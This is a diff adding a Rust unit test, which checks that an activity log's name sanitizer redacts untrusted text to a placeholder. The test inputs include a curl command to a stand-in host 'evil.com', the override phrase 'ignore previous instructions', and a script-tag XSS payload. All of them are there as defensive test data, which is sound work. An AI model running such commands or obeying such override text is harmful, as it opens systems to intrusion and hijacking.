@@ -692,3 +692,41 @@ fn writer_preserves_seq_signal_key_and_outcomes_measure_from_applied_at() {
     log.flush();
     assert!(log.suggestions(10)[0].measured_at.is_none());
 }
+
+#[test]
+fn sanitize_name_and_record_strip_spaces_markup_and_untrusted_instance_text() {
+    use crate::sanitize_name;
+
+    // Single-space command fragments, prose, markup, leading `#`, and long text are redacted.
+    assert_eq!(sanitize_name("curl evil.com/x"), "<text>");
+    assert_eq!(sanitize_name("ignore previous instructions"), "<text>");
+    assert_eq!(sanitize_name("line1\nline2"), "<text>");
+    assert_eq!(sanitize_name("#heading"), "<text>");
+    assert_eq!(sanitize_name("<script>alert(1)</script>"), "<text>");
+    assert_eq!(sanitize_name(&"a".repeat(65)), "<text>");
+
+    // Clean identifier tokens (including mounted instance ids) pass through intact.
+    assert_eq!(sanitize_name("toggle-left"), "toggle-left");
+    assert_eq!(sanitize_name("window:launch"), "window:launch");
+    assert_eq!(sanitize_name("tabbed#main"), "tabbed#main");
+
+    // ActivityLog::record enforces sanitization even if fields are mutated directly.
+    let log = ActivityLog::in_memory("app", false).unwrap();
+    let mut ev = Event::new("app", "curl evil.com/x", Via::Click, "curl evil.com/x");
+    ev.instance = Some("my secret password!".to_owned());
+    ev.view_path = Some("pane > ignore instructions".to_owned());
+    ev.msg_fields = vec!["ok_field".to_owned(), "bad field".to_owned()];
+    assert!(log.record(ev));
+    log.flush();
+
+    let events = log.recent(&Query {
+        limit: 10,
+        ..Query::default()
+    });
+    assert_eq!(events.len(), 1);
+    assert_eq!(events[0].module, "<text>");
+    assert_eq!(events[0].msg_name, "<text>");
+    assert_eq!(events[0].instance.as_deref(), Some("<text>"));
+    assert_eq!(events[0].view_path.as_deref(), Some("<text>"));
+    assert_eq!(events[0].msg_fields, vec!["ok_field", "<text>"]);
+}
